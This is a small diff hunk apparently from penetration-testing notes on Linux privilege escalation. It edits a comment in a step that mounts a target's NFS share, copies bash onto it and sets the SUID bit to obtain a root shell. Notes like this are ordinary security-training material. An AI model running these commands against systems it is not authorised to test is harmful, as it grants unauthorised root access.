@@ -318,7 +318,7 @@ Linux Privilege Escalation
 > sudo mkdir /mnt/nfs_exploit
 > sudo mount -t nfs <TARGET-IP>:/share /mnt/nfs_exploit -o nolock
 > 
-> # Step 3: Copy bash and set SUID (runs as root on target)
+> # Step 3: Copy bash and set SUID (runs as root on target) prefer /bin/sh no complications
 > sudo cp /bin/bash /mnt/nfs_exploit/bash_suid
 > sudo chmod +s /mnt/nfs_exploit/bash_suid    # Set SUID as root
 > 
